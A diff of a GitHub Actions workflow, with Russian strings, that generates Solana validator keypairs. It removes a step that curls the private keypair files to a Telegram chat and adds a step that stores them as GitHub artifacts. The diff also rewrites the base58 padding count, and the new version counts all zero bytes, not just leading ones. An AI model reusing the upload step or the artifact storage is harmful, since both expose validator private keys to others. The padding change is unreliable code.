@@ -7,10 +7,6 @@ on:
         description: 'Код проверки со страницы Solana'
         required: true
         default: 'QG7HF3'
-      telegram_chat_id:
-        description: 'Твой Telegram Chat ID (необязательно)'
-        required: false
-        default: ''
 
 jobs:
   generate-and-sign:
@@ -30,10 +26,7 @@ jobs:
               while n > 0:
                   n, r = divmod(n, 58)
                   res.append(ALPHABET[r])
-              pad = 0
-              for byte in b:
-                  if byte == 0: pad += 1
-                  else: break
+              pad = sum(1 for byte in b if byte == 0)
               return '1' * pad + ''.join(reversed(res))
 
           os.makedirs("sfdp_keys", exist_ok=True)
@@ -65,16 +58,8 @@ jobs:
           print("==========================================")
           EOF
 
-      - name: Send Private Keypairs to Telegram
-        env:
-          BOT_TOKEN: ${{ secrets.TELEGRAM_BOT_TOKEN }}
-          CHAT_ID: ${{ github.event.inputs.telegram_chat_id || secrets.TELEGRAM_CHAT_ID }}
-        run: |
-          if [ -n "$BOT_TOKEN" ] && [ -n "$CHAT_ID" ]; then
-            curl -s -F chat_id="$CHAT_ID" -F document=@"sfdp_keys/mainnet-validator-keypair.json" -F caption="Mainnet Identity Keypair" "https://telegram.org" > /dev/null
-            curl -s -F chat_id="$CHAT_ID" -F document=@"sfdp_keys/testnet-validator-keypair.json" -F caption="Testnet Identity Keypair" "https://telegram.org" > /dev/null
-            echo "Ключи успешно отправлены в Telegram!"
-          else
-            echo "ВНИМАНИЕ: Не найден TELEGRAM_CHAT_ID."
-          fi
-          rm -rf sfdp_keys
+      - name: Save Keypairs to GitHub Artifacts
+        uses: actions/upload-artifact@v4
+        with:
+          name: solana-validator-keypairs
+          path: sfdp_keys/*.json
